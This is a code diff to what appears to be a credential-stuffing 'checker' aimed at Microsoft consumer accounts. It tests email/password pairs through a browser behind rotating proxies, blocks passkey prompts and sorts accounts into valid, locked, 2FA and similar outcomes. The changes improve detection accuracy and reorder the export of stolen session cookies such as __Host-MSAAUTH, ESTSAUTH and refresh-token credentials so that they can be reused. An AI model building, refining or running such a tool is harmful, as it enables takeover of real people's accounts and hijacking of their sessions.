@@ -43,13 +43,35 @@ MODE
 VERDICT CONTRACT
 ----------------
   valid     password accepted AND the mailbox opened with no login form
-  invalid   Microsoft rejected the password, or no such account
+  invalid   password rejected on TWO independent attempts, or no such account
   locked    locked / suspended / blocked / unusual activity
-  twofa     password accepted, a second factor is demanded, mailbox did not open
+  twofa     password accepted, a REAL second factor is demanded
   error     transport, timeout, browser or proxy - not an account fact
 
 A password submit alone is never proof. Every non-rejected outcome goes on to
 open the mailbox, and only that is allowed to return `valid`.
+
+ONE-SHOT RETRY ON A REJECTION
+-----------------------------
+A web sign-in can be refused for reasons that are not the password: a form POST
+that lost its React state, or the risk engine answering a bot-looking session.
+A single refusal is therefore not a verdict. `login()` runs the whole flow
+again on a fresh page load once, and only a second refusal returns `invalid`.
+The detail says which attempt decided it.
+
+"HELP US PROTECT YOUR ACCOUNT" IS NOT 2FA
+-----------------------------------------
+It is a recovery nudge shown AFTER a correct password, and the mailbox opens
+straight through it. It has its own bucket now instead of being folded into the
+real second-factor table, which is what produced the self-contradictory
+"second factor required / mailbox opened" line.
+
+KEY COOKIES
+-----------
+`__Host-MSAAUTH` is the current auth token and `amsc` the MSAL artifact. The old
+`MSPAuth` is largely retired. The key export is ordered session-first and
+`MUID`/`buid` - device ids, not session - come last, so the key COUNT means
+something.
 
 PROXY HEALTH GATE
 -----------------
@@ -133,11 +155,16 @@ BLOCK_PASSKEY_JS = r"""
 })();
 """
 
-KEY_COOKIE_NAMES = frozenset({
-    "MSPAuth", "MSPProf", "MSPSecAuth", "WLSSC", "RPSSecAuth", "ANON", "PPAuth",
-    "FedAuth", "__Host-MSAAUTHP", "ESTSAUTHPERSISTENT", "ESTSAUTH",
-    "ESTSAUTHLIGHT", "buid", "MUID", "x-ms-RefreshTokenCredential",
-})
+# Session-carrying cookies only, in the order they are worth reading.
+# __Host-MSAAUTH and amsc are the live ones; MUID/buid are device ids and last.
+KEY_COOKIE_ORDER = (
+    "__Host-MSAAUTH", "ESTSAUTHPERSISTENT", "ESTSAUTH", "amsc",
+    "x-ms-RefreshTokenCredential", "MSPAuth", "MSPProf", "MSPSecAuth", "WLSSC",
+    "RPSSecAuth", "PPAuth", "FedAuth", "ESTSAUTHLIGHT", "ANON", "MSPOK",
+    "MSPRequ", "IPT", "esctx", "stsservicecookie", "OParams", "RPSMaybe",
+    "buid", "MUID",
+)
+KEY_COOKIE_NAMES = frozenset(KEY_COOKIE_ORDER)
 
 # Proxy gate floors. 1 alive is the hard minimum; the fraction stops a run from
 # starting on a pool that is 95% dead and will spend its whole budget rotating.
@@ -146,19 +173,28 @@ GATE_MIN_FRACTION = 0.15
 GATE_PROBE_TIMEOUT = 6.0
 GATE_PROBE_THREADS = 16
 
+# How many independent sign-in attempts before a rejection is called invalid.
+ATTEMPTS = 2
+# How long the in-flight sign-in POST is given before the mailbox is opened
+# anyway, instead of burning the whole settle budget on it.
+POST_SRF_GRACE = 8.0
+
 _NOACCT = ("couldn't find an account", "doesn't exist", "no account",
            "not a valid", "isn't registered")
 _LOCK = ("locked", "suspended", "blocked", "unusual activity",
          "we've noticed some unusual", "temporarily blocked")
+# A REAL second factor. "help us protect your account" is deliberately NOT here.
 _2FA = ("approve sign in", "approve the sign-in", "enter code", "enter the code",
         "verification code", "two-step", "two step", "authenticator",
-        "we sent a code", "we'll send a code", "verify your identity",
-        "help us protect your account")
+        "we sent a code", "we'll send a code", "verify your identity")
+# A post-password recovery nudge. The mailbox opens straight through it.
+_NUDGE = ("help us protect your account", "add a phone", "keep your account secure",
+          "add recovery", "protect your account")
 _BADPW = ("that password is incorrect", "account or password is incorrect",
           "your account or password is incorrect", "incorrect", "doesn't match",
           "wrong password", "try again")
 _PASSKEY = ("signing in with your passkey", "verifying", "use your passkey",
-            "sign in another way")
+            "sign in in another way", "sign in another way")
 _SUCCESS_HOSTS = ("outlook.live.com", "outlook.office365.com",
                   "account.microsoft.com", "outlook.office.com")
 
@@ -399,7 +435,17 @@ def to_netscape(cookies):
 
 
 def key_cookies(cookies):
-    return [c for c in (cookies or []) if c.get("name") in KEY_COOKIE_NAMES]
+    """Session-carrying cookies, in KEY_COOKIE_ORDER.
+
+    Ordered and de-duplicated by name, so the count in the UI means "session
+    material", not "one device id".
+    """
+    picked = {}
+    for c in cookies or []:
+        name = c.get("name")
+        if name in KEY_COOKIE_NAMES and name not in picked:
+            picked[name] = c
+    return [picked[n] for n in KEY_COOKIE_ORDER if n in picked]
 
 
 def save_session(cookies, state, email, out_dir):
@@ -606,7 +652,14 @@ def _wait_password(page, t, budget=25.0):
 
 
 def _settle(page, t, budget=30.0):
+    """Poll after the password submit until something terminal is on screen.
+
+    v13.86: `ppsecure/post.srf` is the sign-in POST IN FLIGHT, not an unknown
+    page. A run once sat on it for the full 30 s budget and reported `unknown`.
+    It is given POST_SRF_GRACE and then the mailbox proof is taken instead.
+    """
     end = time.time() + budget
+    srf_since = None
     while time.time() < end:
         url = (page.url or "").lower()
         body = _body(page)
@@ -617,11 +670,22 @@ def _settle(page, t, budget=30.0):
             t("DOM", "stay-signed-in prompt")
             return
         for name, group in (("no-account", _NOACCT), ("locked", _LOCK),
-                            ("second-factor", _2FA), ("bad-password", _BADPW)):
+                            ("second-factor", _2FA), ("recovery-nudge", _NUDGE),
+                            ("bad-password", _BADPW)):
             for sig in group:
                 if sig in body:
                     t("DOM", "signal: %s (%r)" % (name, sig))
                     return
+        if "post.srf" in url:
+            if srf_since is None:
+                srf_since = time.time()
+                t("NAV", "sign-in POST in flight (post.srf)")
+            elif (time.time() - srf_since) > POST_SRF_GRACE:
+                t("WARN", "post.srf still in flight after %.0fs - proving on the "
+                          "mailbox instead" % POST_SRF_GRACE)
+                return
+        else:
+            srf_since = None
         time.sleep(0.8)
     t("WARN", "settle budget exhausted on %s" % page.url)
 
@@ -642,12 +706,15 @@ def _read_outcome(page, t):
             return "locked", "locked, suspended or blocked"
     for sig in _2FA:
         if sig in body:
-            return "twofa", "password accepted, second factor required"
+            return "twofa", "second factor demanded"
+    for sig in _NUDGE:
+        if sig in body:
+            return "nudge", "password accepted, recovery nudge shown"
     for sig in _BADPW:
         if sig in body:
             return "invalid", "password rejected"
     if "proofs" in url or "identity" in url or "fido" in url:
-        return "twofa", "second factor required (url)"
+        return "twofa", "second factor demanded (url)"
     return "unknown", "unrecognised page: %s" % (page.url or "?")
 
 
@@ -676,15 +743,8 @@ def _confirm_mailbox(page, t, budget=30.0):
 
 
 # --------------------------------------------------------------------- the flow
-def login(page, email, password, mode="block", trace=None, email_label=""):
-    """Run the sign-in. Returns (status, detail). Never raises."""
-    def t(level, msg):
-        if callable(trace):
-            try:
-                trace(level, msg)
-            except Exception:
-                pass
-
+def _login_once(page, email, password, mode, t):
+    """One full sign-in. Returns (status, detail). Never raises."""
     t("STEP", "mode=%s" % mode)
     try:
         page.goto(MS_LOGIN_URL, wait_until="domcontentloaded", timeout=45000)
@@ -796,18 +856,51 @@ def login(page, email, password, mode="block", trace=None, email_label=""):
     status, detail = _read_outcome(page, t)
     t("STEP", "read as %s (%s)" % (status, detail))
 
-    # v13.86: EVERY non-rejected outcome is proven on the mailbox now. A 2FA read
-    # used to return without proof, so a post-password interstitial became a
-    # false 2FA - which is what the first live run produced.
-    if status in ("valid", "twofa", "unknown"):
+    # EVERY non-rejected outcome is proven on the mailbox. A 2FA read that never
+    # opened the mailbox is a guess, not an answer.
+    if status in ("valid", "twofa", "nudge", "unknown"):
         ok, why = _confirm_mailbox(page, t)
         if ok:
+            if status == "valid":
+                return "valid", detail + " / " + why
             return "valid", detail + " / " + why
         if status == "valid":
             return "twofa", "password accepted, mailbox blocked: " + why
+        if status == "nudge":
+            return "nudge", "password accepted, mailbox blocked: " + why
         return status, detail + " / mailbox: " + why
 
     return status, detail
+
+
+def login(page, email, password, mode="block", trace=None, email_label="",
+          attempts=ATTEMPTS):
+    """Run the sign-in, retrying a rejection once. Returns (status, detail).
+
+    A refusal on a web sign-in can come from a lost form POST or from the risk
+    engine rather than from the password, so one refusal is not a verdict. The
+    whole flow is re-run on a fresh page load, and only the second refusal
+    returns `invalid`.
+    """
+    def t(level, msg):
+        if callable(trace):
+            try:
+                trace(level, msg)
+            except Exception:
+                pass
+
+    attempts = max(1, int(attempts or 1))
+    status, detail = "error", ""
+    for n in range(1, attempts + 1):
+        if n > 1:
+            t("STEP", "--- attempt %d/%d on a fresh load ---" % (n, attempts))
+        status, detail = _login_once(page, email, password, mode, t)
+        if status != "invalid":
+            if n > 1:
+                detail = "%s (attempt %d)" % (detail, n)
+            return status, detail
+        t("WARN", "attempt %d refused: %s" % (n, detail))
+    return "invalid", "%s (confirmed on %d attempts)" % (detail, attempts)
 
 
 # --------------------------------------------------------------------- public
